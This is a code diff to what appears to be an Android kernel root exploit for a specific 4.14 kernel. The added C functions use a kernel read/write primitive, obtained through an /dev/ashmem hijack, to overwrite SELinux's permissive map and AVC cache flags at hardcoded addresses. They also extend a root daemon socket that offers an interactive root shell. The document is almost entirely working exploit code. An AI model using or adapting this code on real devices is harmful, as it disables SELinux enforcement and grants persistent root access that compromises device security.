@@ -174,6 +174,11 @@ static void LOG(const char *fmt, ...);
 #define POL_NODES               8          /* 8*384=3072 > 本机最大 type 2671 */
 
 static uint64_t g_slide, g_text;
+/* SELinux 有效模式控制（permissive_map 热切换）：root daemon 用于 App 切换与状态查询 */
+static uintptr_t payload_base;
+static uint64_t g_selinux_orig_node = 0;
+static uint32_t g_selinux_orig_hi = 0;
+static int g_selinux_perm_armed = 0;
 
 struct s_gp {
   char name[80];
@@ -514,6 +519,245 @@ static ssize_t noh_kwrite(int fd, uintptr_t target, const void *data, size_t len
   return pwrite(fd, data, len, pos);
 }
 
+/* ===================== 运行时 SELinux 有效模式切换（policydb.permissive_map） =====================
+ * 说明：NOH 4.14.116 内核未启用 CONFIG_SECURITY_SELINUX_DEVELOP / DISABLE，
+ *       selinux_enforcing 在编译期被宏展开为常量 1，sel_write_enforce/sel_write_disable 均为 NULL，
+ *       因此 /sys/fs/selinux/{enforce,disable} 的 write 永远返回 -EINVAL（setenforce 无效）。
+ *       当前 root 链通过 policydb.permissive_map 把全部 type 置为 permissive 来绕过 AVC；
+ *       这里用同一原语控制“有效模式”：armed=Permissive，恢复原始 permissive_map + 清 AVC
+ *       AVD_FLAGS_PERMISSIVE 位=Enforcing。仅改变 SELinux 决策，不改内核只读常量。
+ */
+static void noh_selinux_write_state_file(void) {
+  const char *tmp = "/data/local/tmp/.noh_selinux_state.tmp";
+  const char *dst = "/data/local/tmp/.noh_selinux_state";
+  int fd = open(tmp, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+  if (fd >= 0) {
+    const char *str = g_selinux_perm_armed ? "Permissive\n" : "Enforcing\n";
+    ssize_t w = write(fd, str, strlen(str)); (void)w;
+    close(fd);
+    chmod(tmp, 0644);
+    rename(tmp, dst);
+    chmod(dst, 0644);
+  }
+}
+
+static uint32_t g_selinux_keep_shell_type = 0;
+static uint32_t g_selinux_keep_app_type = 0;
+static uint32_t g_selinux_keep_sids[64];
+static int g_selinux_keep_sid_n = 0;
+
+static int noh_selinux_type_name(uint32_t type, char *out, size_t cap) {
+  if (!out || cap < 2 || type < 1) return -1;
+  uint64_t tbl_type = 0;
+  if (noh_kread(g_rwfd, (uintptr_t)(g_text + OFF_POLICYDB + 0x98 + 0x08), &tbl_type, 8) != 8 ||
+      tbl_type < 0xffffff8000000000ULL) return -1;
+  uint64_t np = 0;
+  if (noh_kread(g_rwfd, (uintptr_t)(tbl_type + (uint64_t)(type - 1) * 8), &np, 8) != 8 ||
+      np < 0xffffff8000000000ULL) return -1;
+  memset(out, 0, cap);
+  if (noh_kread(g_rwfd, (uintptr_t)np, out, cap - 1) <= 0) return -1;
+  out[cap - 1] = 0;
+  return 0;
+}
+
+static int noh_selinux_resolve_keep_types(void) {
+  const char *want_shell = "shell";
+  const char *want_app = "untrusted_app_27";
+  char nm[80];
+  g_selinux_keep_shell_type = 0;
+  g_selinux_keep_app_type = 0;
+  /* 已知 NOH 策略值：shell=1153、untrusted_app_27=1183；先校验，策略变更时回退全表扫描 */
+  if (noh_selinux_type_name(1153, nm, sizeof(nm)) == 0 && strcmp(nm, want_shell) == 0)
+    g_selinux_keep_shell_type = 1153;
+  if (noh_selinux_type_name(1183, nm, sizeof(nm)) == 0 && strcmp(nm, want_app) == 0)
+    g_selinux_keep_app_type = 1183;
+  if (!g_selinux_keep_shell_type || !g_selinux_keep_app_type) {
+    for (uint32_t t = 1; t <= 2671; t++) {
+      if (noh_selinux_type_name(t, nm, sizeof(nm)) != 0) continue;
+      if (!g_selinux_keep_shell_type && strcmp(nm, want_shell) == 0) g_selinux_keep_shell_type = t;
+      if (!g_selinux_keep_app_type && strcmp(nm, want_app) == 0) g_selinux_keep_app_type = t;
+      if (g_selinux_keep_shell_type && g_selinux_keep_app_type) break;
+    }
+  }
+  return (g_selinux_keep_shell_type && g_selinux_keep_app_type) ? 0 : -1;
+}
+
+static void noh_selinux_collect_keep_sids(void) {
+  g_selinux_keep_sid_n = 0;
+  uint64_t htab = 0;
+  if (noh_kread(g_rwfd, (uintptr_t)(g_text + 0x03105f78ULL), &htab, 8) != 8 ||
+      htab < 0xffffff8000000000ULL) return;
+  for (int b = 0; b < 128; b++) {
+    uint64_t node = 0;
+    if (noh_kread(g_rwfd, (uintptr_t)(htab + (uint64_t)b * 8), &node, 8) != 8) continue;
+    int guard = 0;
+    while (node >= 0xffffff8000000000ULL && guard++ < 8000) {
+      uint64_t nd[11];
+      memset(nd, 0, sizeof(nd));
+      if (noh_kread(g_rwfd, (uintptr_t)node, nd, sizeof(nd)) != (ssize_t)sizeof(nd)) break;
+      uint32_t sid = (uint32_t)(nd[0] & 0xffffffffULL);
+      uint32_t type = (uint32_t)(nd[2] & 0xffffffffULL);
+      if (type == g_selinux_keep_shell_type || type == g_selinux_keep_app_type) {
+        int exists = 0;
+        for (int i = 0; i < g_selinux_keep_sid_n; i++) if (g_selinux_keep_sids[i] == sid) { exists = 1; break; }
+        if (!exists && g_selinux_keep_sid_n < (int)(sizeof(g_selinux_keep_sids) / sizeof(g_selinux_keep_sids[0])))
+          g_selinux_keep_sids[g_selinux_keep_sid_n++] = sid;
+      }
+      node = nd[10];
+    }
+  }
+}
+
+static int noh_selinux_is_keep_sid(uint32_t sid) {
+  for (int i = 0; i < g_selinux_keep_sid_n; i++) if (g_selinux_keep_sids[i] == sid) return 1;
+  return 0;
+}
+
+static int noh_selinux_patch_avc(int permissive, int *out_nodes, int *out_patched, int *out_bad) {
+  int fd = g_rwfd;
+  *out_nodes = 0; *out_patched = 0; *out_bad = 0;
+  if (fd < 0) return -1;
+  /* 4.14 avc_lookup：avc_cache.slots[512] @ g_text+0x030fd0b8；
+   * avc_node: ssid@0 tsid@4 tclass@8 avd.allowed@0xc avd.flags@0x10 -> node+0x1c
+   *           list.next@0x28；bit0=AVD_FLAGS_PERMISSIVE */
+  uintptr_t avc_slots = (uintptr_t)(g_text + 0x030fd0b8ULL);
+  uint64_t slots[512];
+  memset(slots, 0, sizeof(slots));
+  if (noh_kread(fd, avc_slots, slots, sizeof(slots)) != (ssize_t)sizeof(slots)) return -1;
+  int nodes = 0, patched = 0, bad = 0;
+  for (int i = 0; i < 512; i++) {
+    uint64_t p = slots[i];
+    int guard = 0;
+    while (p && guard++ < 2048) {
+      uint64_t node = p - 0x28;
+      unsigned char nb[0x40];
+      if (noh_kread(fd, (uintptr_t)node, nb, sizeof(nb)) != (ssize_t)sizeof(nb)) { bad++; break; }
+      uint32_t fl = 0, ssid = 0;
+      memcpy(&fl, nb + 0x1c, 4);
+      memcpy(&ssid, nb + 0, 4);
+      nodes++;
+      int want = permissive ? 1 : (noh_selinux_is_keep_sid(ssid) ? 1 : 0);
+      uint32_t nf = want ? (fl | 1u) : (fl & ~1u);
+      if (nf != fl) {
+        if (noh_kwrite(fd, (uintptr_t)(node + 0x1c), &nf, 4) == 4) patched++; else bad++;
+      }
+      uint64_t nextp = 0;
+      memcpy(&nextp, nb + 0x28, 8);
+      p = nextp;
+    }
+  }
+  *out_nodes = nodes; *out_patched = patched; *out_bad = bad;
+  return bad ? -1 : 0;
+}
+
+/* 把 fake permissive ebitmap 写入 payload 页，并更新 policydb.permissive_map 指针。
+ * full=1: 覆盖 type 0..3071（有效 Permissive）。
+ * full=0: 只覆盖 shell / untrusted_app_27（系统域 Enforcing，但保留 App/root 控制通道）。 */
+static int noh_selinux_write_map(int full, char *msg, size_t cap) {
+  uintptr_t pn_addr = (uintptr_t)(g_text + OFF_POLICYDB_PERM_NODE);
+  uintptr_t ph_addr = (uintptr_t)(g_text + OFF_POLICYDB_PERM_HI);
+  unsigned char nodes[POL_NODES * 64];
+  memset(nodes, 0, sizeof(nodes));
+  uint64_t node_ptr = (uint64_t)(payload_base + POL_NODE_OFF);
+  uint32_t hi = POL_NODES * 384 + 64;
+  if (full) {
+    for (int i = 0; i < POL_NODES; i++) {
+      unsigned char *np = nodes + i * 64;
+      uint64_t next = (i + 1 < POL_NODES) ? (uint64_t)(payload_base + POL_NODE_OFF + (uintptr_t)((i + 1) * 64)) : 0;
+      memcpy(np + 0, &next, 8);
+      for (int j = 0; j < 6; j++) { uint64_t fullmap = ~0ULL; memcpy(np + 8 + j * 8, &fullmap, 8); }
+      uint32_t sb = (uint32_t)(i * 384);
+      memcpy(np + 0x38, &sb, 4);
+    }
+    if (noh_kwrite(g_rwfd, payload_base + POL_NODE_OFF, nodes, sizeof(nodes)) != (ssize_t)sizeof(nodes)) {
+      snprintf(msg, cap, "NOH_SELINUX_FAIL write_nodes");
+      return -1;
+    }
+  } else {
+    if (noh_selinux_resolve_keep_types() != 0) {
+      snprintf(msg, cap, "NOH_SELINUX_FAIL resolve_types");
+      return -1;
+    }
+    uint32_t types[2] = { g_selinux_keep_shell_type, g_selinux_keep_app_type };
+    uint32_t bases[2] = { 0, 0 }; int nb = 0;
+    for (int i = 0; i < 2; i++) {
+      uint32_t b0 = (types[i] / 384) * 384;
+      int seen = 0; for (int j = 0; j < nb; j++) if (bases[j] == b0) seen = 1;
+      if (!seen && nb < 2) bases[nb++] = b0;
+    }
+    for (int i = 0; i < nb; i++) {
+      unsigned char *np = nodes + i * 64;
+      uint64_t next = (i + 1 < nb) ? (uint64_t)(payload_base + POL_NODE_OFF + (uintptr_t)((i + 1) * 64)) : 0;
+      memcpy(np + 0, &next, 8);
+      uint32_t sb = bases[i];
+      memcpy(np + 0x38, &sb, 4);
+    }
+    for (int t = 0; t < 2; t++) {
+      uint32_t b0 = (types[t] / 384) * 384;
+      int idx = 0; for (int i = 0; i < nb; i++) if (bases[i] == b0) idx = i;
+      uint32_t bit = types[t] - b0;
+      uint32_t word = bit / 64, bo = bit % 64;
+      uint64_t cur = 0;
+      memcpy(&cur, nodes + idx * 64 + 8 + word * 8, 8);
+      cur |= (1ULL << bo);
+      memcpy(nodes + idx * 64 + 8 + word * 8, &cur, 8);
+    }
+    hi = 0;
+    for (int t = 0; t < 2; t++) if (types[t] + 1 > hi) hi = types[t] + 1;
+    size_t wlen = (size_t)nb * 64;
+    if (noh_kwrite(g_rwfd, payload_base + POL_NODE_OFF, nodes, wlen) != (ssize_t)wlen) {
+      snprintf(msg, cap, "NOH_SELINUX_FAIL write_keep_nodes");
+      return -1;
+    }
+  }
+  uint64_t want_node = node_ptr;
+  ssize_t w1 = noh_kwrite(g_rwfd, pn_addr, &want_node, 8);
+  ssize_t w2 = noh_kwrite(g_rwfd, ph_addr, &hi, 4);
+  uint64_t got_node = 0; uint32_t got_hi = 0;
+  noh_kread(g_rwfd, pn_addr, &got_node, 8);
+  noh_kread(g_rwfd, ph_addr, &got_hi, 4);
+  if (w1 != 8 || w2 != 4 || got_node != want_node || got_hi != hi) {
+    snprintf(msg, cap, "NOH_SELINUX_FAIL map write=%zd/%zd node=%016llx hi=%u",
+             w1, w2, (unsigned long long)got_node, got_hi);
+    return -1;
+  }
+  return 0;
+}
+
+static int noh_selinux_set_effective(int permissive, char *msg, size_t cap) {
+  if (g_rwfd < 0 || !g_text || !payload_base) {
+    snprintf(msg, cap, "NOH_SELINUX_FAIL no_krw");
+    return -1;
+  }
+  if (!permissive) {
+    if (noh_selinux_resolve_keep_types() != 0) {
+      snprintf(msg, cap, "NOH_SELINUX_FAIL resolve_types");
+      return -1;
+    }
+    noh_selinux_collect_keep_sids();
+  }
+  int nodes = 0, patched = 0, bad = 0, ar = 0;
+  if (noh_selinux_write_map(permissive, msg, cap) != 0) return -1;
+  /* 只在关闭全 permissive 时做第二遍：第一遍后等待 100ms，清掉切换瞬间并发计算遗留的
+   * AVD_FLAGS_PERMISSIVE 节点（shell/App 控制域的条目会按 keep_sid 保留 bit0）。 */
+  for (int pass = 0; pass < (permissive ? 1 : 2); pass++) {
+    int n2 = 0, p2 = 0, b2 = 0;
+    ar = noh_selinux_patch_avc(permissive, &n2, &p2, &b2);
+    nodes = n2; patched += p2; bad += b2;
+    if (!permissive && pass == 0) usleep(100000);
+  }
+  g_selinux_perm_armed = permissive ? 1 : 0;
+  noh_selinux_write_state_file();
+  if (ar != 0 || bad != 0) {
+    snprintf(msg, cap, "NOH_SELINUX_PARTIAL mode=%s avc_nodes=%d patched=%d bad=%d keep_sids=%d",
+             permissive ? "Permissive" : "Enforcing", nodes, patched, bad, g_selinux_keep_sid_n);
+    return -1;
+  }
+  snprintf(msg, cap, "NOH_SELINUX_OK mode=%s avc_nodes=%d patched=%d keep_sids=%d",
+           permissive ? "Permissive" : "Enforcing", nodes, patched, g_selinux_keep_sid_n);
+  return 0;
+}
+
 
 
 /* ===================== 日志（裸 fd，便于挪到高位避免被 dup2 覆盖） ===================== */
@@ -701,6 +945,7 @@ static void root_daemon_main(void) {
    * /data/adb/lspd）；同时补上命令服务需要的 PATH/HOME。 */
   setenv("PATH", "/system/bin:/system/xbin:/vendor/bin:/sbin:/product/bin:/data/local/tmp", 1);
   setenv("HOME", "/data/local/tmp", 1);
+  noh_selinux_write_state_file();
   unlink(ROOT_SOCK_PATH);
   int srv = socket(AF_UNIX, SOCK_STREAM | SOCK_CLOEXEC, 0);
   if (srv < 0) _exit(120);
@@ -727,6 +972,23 @@ static void root_daemon_main(void) {
     cmd[n] = 0;
     while (n > 0 && (cmd[n - 1] == '\n' || cmd[n - 1] == '\r')) cmd[--n] = 0;
     if (n == 0) { close(c); continue; }
+    if (strncmp(cmd, "__NOH_SELINUX_", 14) == 0) {
+      char sout[512];
+      if (strcmp(cmd, "__NOH_SELINUX_STATE__") == 0) {
+        snprintf(sout, sizeof(sout), "NOH_SELINUX_STATE=%s\n__RC=0__\n",
+                 g_selinux_perm_armed ? "PERMISSIVE" : "ENFORCING");
+      } else if (strncmp(cmd, "__NOH_SELINUX_SET__", 19) == 0) {
+        int target = atoi(cmd + 19);
+        char smsg[384];
+        int sr = noh_selinux_set_effective(target ? 1 : 0, smsg, sizeof(smsg));
+        snprintf(sout, sizeof(sout), "%s\n__RC=%d__\n", smsg, sr == 0 ? 0 : 1);
+      } else {
+        snprintf(sout, sizeof(sout), "NOH_SELINUX_UNKNOWN\n__RC=2__\n");
+      }
+      ssize_t sw = write(c, sout, strlen(sout)); (void)sw;
+      close(c);
+      continue;
+    }
     if (strcmp(cmd, "!SHELL") == 0) {
       /* Magisk-style interactive su shell: run /system/bin/sh with the socket as stdio */
       pid_t sp = fork();
@@ -774,7 +1036,6 @@ static void put32(unsigned char *p, size_t off, uint32_t v) { memcpy(p + off, &v
 
 /* ===================== 泄漏出来的地址 / payload 地址 ===================== */
 static uintptr_t page_base;
-static uintptr_t payload_base;
 static uintptr_t fake_fops;
 static uintptr_t fake_lock;
 static uintptr_t fake_w0;
@@ -1794,6 +2055,7 @@ int main(int argc, char **argv) {
   int hijacked = 0, restored = 0, safe_exit = 0;
   {
     hfd = open("/dev/ashmem", O_RDWR | O_CLOEXEC);
+    if (hfd >= 0) g_rwfd = hfd;
     LOG("[*] hijack: open(/dev/ashmem) fd=%d errno=%d", hfd, errno);
     if (hfd >= 0) {
       char lbuf[64];
@@ -1947,6 +2209,8 @@ int main(int argc, char **argv) {
               ssize_t rh = noh_kread(hfd, ph_addr, &old_hi, 4);
               int rhe = errno;
               noh_kread(hfd, ph_addr + 4, &old_prot, 4);
+              g_selinux_orig_node = old_node;
+              g_selinux_orig_hi = old_hi;
               LOG("[*] v11: policydb.permissive_map before node=%016llx highbit=%u protect=%u (rd=%zd/e%d,%zd/e%d)",
                   (unsigned long long)old_node, old_hi, old_prot, rn, rne, rh, rhe);
 
@@ -1983,6 +2247,8 @@ int main(int argc, char **argv) {
               LOG("[*] v11: write node=%zd(e%d) hi=%zd(e%d) -> readback node=%016llx(%zd/e%d) hi=%u(%zd/e%d) %s",
                   w1, e1, w2, e2, (unsigned long long)rn2, rr1, rr1e, rh2, rr2, rr2e,
                   (rr1 == 8 && rn2 == new_node && rr2 == 4 && rh2 == new_hi) ? "PERM_ARMED" : "PERM_WRITE_FAILED");
+              g_selinux_perm_armed = (rr1 == 8 && rn2 == new_node && rr2 == 4 && rh2 == new_hi) ? 1 : 0;
+              noh_selinux_write_state_file();
 
               /* ---------- v14: 把已缓存的 AVC 节点全部标上 AVD_FLAGS_PERMISSIVE（bit0） ----------
                * 4.14 avc_lookup 0x718044：avc_cache.slots[512] @ g_text+0x030fd0b8；
